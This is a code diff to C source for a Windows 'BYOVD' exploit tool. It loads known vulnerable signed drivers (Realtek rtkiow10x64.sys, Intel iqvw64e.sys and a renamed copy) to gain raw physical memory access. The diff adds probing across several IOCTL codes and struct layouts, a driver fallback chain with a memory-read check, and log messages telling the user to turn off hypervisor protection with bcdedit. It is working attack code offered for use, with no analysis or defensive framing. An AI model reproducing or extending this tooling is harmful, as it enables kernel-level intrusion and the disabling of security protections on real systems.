@@ -145,12 +145,37 @@ typedef enum _VULN_DRIVER_TYPE {
 static VULN_DRIVER_TYPE g_VulnType = VULN_NONE;
 static HANDLE g_hDev = INVALID_HANDLE_VALUE;
 
-/* --- Realtek rtkiow10x64.sys IOCTLs --- */
+/* --- Realtek rtkiow10x64.sys IOCTLs ---
+ * Multiple IOCTL variants exist across driver versions.
+ * We try each until one works. */
 #define RTKIO_DEVICE_NAME    L"\\\\.\\rtkio"
 #define RTKIO_SERVICE_NAME   L"rtkio"
 
-#define IOCTL_RTKIO_MAP      CTL_CODE(0x8000, 0x800, METHOD_BUFFERED, FILE_ANY_ACCESS)
-#define IOCTL_RTKIO_UNMAP    CTL_CODE(0x8000, 0x801, METHOD_BUFFERED, FILE_ANY_ACCESS)
+static ULONG g_RtkioMapIoctl = 0;
+static ULONG g_RtkioUnmapIoctl = 0;
+
+static const struct {
+    ULONG map;
+    ULONG unmap;
+    const char *desc;
+} g_RtkioIoctls[] = {
+    { CTL_CODE(0x8000, 0x800, METHOD_BUFFERED, FILE_ANY_ACCESS),
+      CTL_CODE(0x8000, 0x801, METHOD_BUFFERED, FILE_ANY_ACCESS),
+      "v1 (0x8000/0x800)" },
+    { CTL_CODE(0x8000, 0x802, METHOD_BUFFERED, FILE_ANY_ACCESS),
+      CTL_CODE(0x8000, 0x803, METHOD_BUFFERED, FILE_ANY_ACCESS),
+      "v2 (0x8000/0x802)" },
+    { CTL_CODE(0x8000, 0x900, METHOD_BUFFERED, FILE_ANY_ACCESS),
+      CTL_CODE(0x8000, 0x901, METHOD_BUFFERED, FILE_ANY_ACCESS),
+      "v3 (0x8000/0x900)" },
+    { CTL_CODE(0x22, 0x800, METHOD_BUFFERED, FILE_ANY_ACCESS),
+      CTL_CODE(0x22, 0x801, METHOD_BUFFERED, FILE_ANY_ACCESS),
+      "v4 (0x22/0x800)" },
+    { CTL_CODE(0x22, 0x802, METHOD_BUFFERED, FILE_ANY_ACCESS),
+      CTL_CODE(0x22, 0x803, METHOD_BUFFERED, FILE_ANY_ACCESS),
+      "v5 (0x22/0x802)" },
+};
+#define RTKIO_IOCTL_COUNT (sizeof(g_RtkioIoctls) / sizeof(g_RtkioIoctls[0]))
 
 #pragma pack(push, 1)
 typedef struct _RTKIO_MAP_IN {
@@ -160,7 +185,7 @@ typedef struct _RTKIO_MAP_IN {
 
 typedef struct _RTKIO_MAP_OUT {
     ULONG_PTR PhysAddr;
-    ULONG_PTR MappedVA;     /* user VA returned */
+    ULONG_PTR MappedVA;
     ULONG     Size;
 } RTKIO_MAP_OUT;
 
@@ -169,6 +194,13 @@ typedef struct _RTKIO_UNMAP_IN {
     ULONG_PTR MappedVA;
     ULONG     Size;
 } RTKIO_UNMAP_IN;
+
+/* Variant B: some versions use 3 ULONG_PTR fields for input */
+typedef struct _RTKIO_MAP_IN_V2 {
+    ULONG_PTR PhysAddr;
+    ULONG_PTR Size;
+    ULONG_PTR Flags;
+} RTKIO_MAP_IN_V2;
 #pragma pack(pop)
 
 /* --- Intel iqvw64e.sys (NAL) IOCTLs --- */
@@ -272,22 +304,60 @@ static void SvcDeleteBootDriver(LPCWSTR serviceName)
 
 static BOOL PhysMap_Rtkio(ULONG_PTR pa, ULONG sz, PULONG_PTR outVA)
 {
-    RTKIO_MAP_IN in = { pa, sz };
-    RTKIO_MAP_OUT out = {0};
     DWORD ret;
-    if (!DeviceIoControl(g_hDev, IOCTL_RTKIO_MAP,
-        &in, sizeof(in), &out, sizeof(out), &ret, NULL))
-        return FALSE;
-    *outVA = out.MappedVA;
-    return (*outVA != 0);
+
+    if (g_RtkioMapIoctl) {
+        /* Already found working IOCTL — use it */
+        RTKIO_MAP_IN in = { pa, sz };
+        RTKIO_MAP_OUT out = {0};
+        if (!DeviceIoControl(g_hDev, g_RtkioMapIoctl,
+            &in, sizeof(in), &out, sizeof(out), &ret, NULL))
+            return FALSE;
+        *outVA = out.MappedVA;
+        return (*outVA != 0);
+    }
+
+    /* Probe all IOCTL variants to find the right one */
+    for (int v = 0; v < (int)RTKIO_IOCTL_COUNT; v++) {
+        /* Try struct variant A (ULONG_PTR + ULONG) */
+        {
+            RTKIO_MAP_IN in = { pa, sz };
+            RTKIO_MAP_OUT out = {0};
+            if (DeviceIoControl(g_hDev, g_RtkioIoctls[v].map,
+                    &in, sizeof(in), &out, sizeof(out), &ret, NULL)
+                && out.MappedVA) {
+                g_RtkioMapIoctl = g_RtkioIoctls[v].map;
+                g_RtkioUnmapIoctl = g_RtkioIoctls[v].unmap;
+                LogOk("rtkio IOCTL found: %s (struct A)", g_RtkioIoctls[v].desc);
+                *outVA = out.MappedVA;
+                return TRUE;
+            }
+        }
+        /* Try struct variant B (3x ULONG_PTR) */
+        {
+            RTKIO_MAP_IN_V2 in2 = { pa, (ULONG_PTR)sz, 0 };
+            RTKIO_MAP_OUT out = {0};
+            if (DeviceIoControl(g_hDev, g_RtkioIoctls[v].map,
+                    &in2, sizeof(in2), &out, sizeof(out), &ret, NULL)
+                && out.MappedVA) {
+                g_RtkioMapIoctl = g_RtkioIoctls[v].map;
+                g_RtkioUnmapIoctl = g_RtkioIoctls[v].unmap;
+                LogOk("rtkio IOCTL found: %s (struct B)", g_RtkioIoctls[v].desc);
+                *outVA = out.MappedVA;
+                return TRUE;
+            }
+        }
+    }
+
+    return FALSE;
 }
 
 static void PhysUnmap_Rtkio(ULONG_PTR pa, ULONG_PTR va, ULONG sz)
 {
     RTKIO_UNMAP_IN in = { pa, va, sz };
     DWORD ret;
-    DeviceIoControl(g_hDev, IOCTL_RTKIO_UNMAP,
-        &in, sizeof(in), NULL, 0, &ret, NULL);
+    DeviceIoControl(g_hDev, g_RtkioUnmapIoctl ? g_RtkioUnmapIoctl :
+        g_RtkioIoctls[0].unmap, &in, sizeof(in), NULL, 0, &ret, NULL);
 }
 
 static BOOL PhysMap_Nal(ULONG_PTR pa, ULONG sz,
@@ -1128,45 +1198,45 @@ int wmain(int argc, wchar_t *argv[])
 
     LogInfo("Loading BYOVD exploit driver (fallback chain)...");
 
+    /* Driver candidates — try each, verify PhysRead works before proceeding */
+    static const struct {
+        LPCWSTR file; LPCWSTR svc; LPCWSTR dev; VULN_DRIVER_TYPE type;
+    } vulnDrivers[] = {
+        { L"rtkiow10x64.sys", RTKIO_SERVICE_NAME, RTKIO_DEVICE_NAME, VULN_RTKIO },
+        { L"iqvw64e.sys",     NAL_SERVICE_NAME,   NAL_DEVICE_NAME,   VULN_NAL },
+        { L"sawaf64e.sys",    NAL_SERVICE_NAME,   NAL_DEVICE_NAME,   VULN_NAL },
+    };
+
     BOOL vulnOk = FALSE;
+    for (int di = 0; di < 3 && !vulnOk; di++) {
+        g_PhysReadFails = 0;
+        if (!TryLoadVulnDriver(exeDir, vulnDrivers[di].file,
+                vulnDrivers[di].svc, vulnDrivers[di].dev, vulnDrivers[di].type))
+            continue;
 
-    /* Try 1: rtkiow10x64.sys (Realtek IO) */
-    vulnOk = TryLoadVulnDriver(exeDir, L"rtkiow10x64.sys",
-        RTKIO_SERVICE_NAME, RTKIO_DEVICE_NAME, VULN_RTKIO);
-
-    /* Try 2: iqvw64e.sys (Intel NAL) */
-    if (!vulnOk) {
-        vulnOk = TryLoadVulnDriver(exeDir, L"iqvw64e.sys",
-            NAL_SERVICE_NAME, NAL_DEVICE_NAME, VULN_NAL);
+        /* Verify physical memory actually works with this driver */
+        UCHAR testBuf[16] = {0};
+        if (PhysRead(0x1000, testBuf, 16)) {
+            LogOk("Physical memory access verified with %ls", vulnDrivers[di].file);
+            vulnOk = TRUE;
+        } else {
+            LogWarn("%ls loaded but PhysRead failed (err=%lu) — trying next driver",
+                vulnDrivers[di].file, GetLastError());
+            UnloadVulnDriver();
+        }
     }
-    /* Also try sawaf64e.sys which is iqvw64e renamed */
-    if (!vulnOk) {
-        vulnOk = TryLoadVulnDriver(exeDir, L"sawaf64e.sys",
-            NAL_SERVICE_NAME, NAL_DEVICE_NAME, VULN_NAL);
-    }
 
     if (!vulnOk) {
-        LogFail("No BYOVD driver could be loaded");
-        printf("       Taruh rtkiow10x64.sys atau iqvw64e.sys di folder yang sama\n");
+        LogFail("No BYOVD driver could access physical memory");
+        LogWarn("Kemungkinan: HVCI/Memory Integrity masih aktif");
+        LogWarn("Coba: bcdedit /set hypervisorlaunchtype off && restart");
+        printf("       Atau taruh rtkiow10x64.sys / iqvw64e.sys di folder yang sama\n");
         goto fail;
     }
 
-    /* Quick physical memory sanity test */
+    /* Count readable pages in first 2MB */
     {
-        UCHAR testBuf[16] = {0};
-        BOOL testOk = PhysRead(0x1000, testBuf, 16);
-        if (testOk) {
-            LogOk("Physical memory access verified (read 0x1000 OK)");
-        } else {
-            LogFail("Physical memory read FAILED at 0x1000 (err=%lu)",
-                GetLastError());
-            LogWarn("BYOVD driver loaded but cannot access physical memory");
-            LogWarn("Kemungkinan: HVCI masih aktif atau driver diblokir");
-            LogWarn("Coba: bcdedit /set hypervisorlaunchtype off && restart");
-            goto cleanup;
-        }
-
-        /* Count how many pages are readable in first 2MB */
+        UCHAR testBuf[16];
         int readable = 0, total = 0;
         for (ULONG_PTR a = 0x1000; a < 0x200000; a += 0x1000) {
             total++;
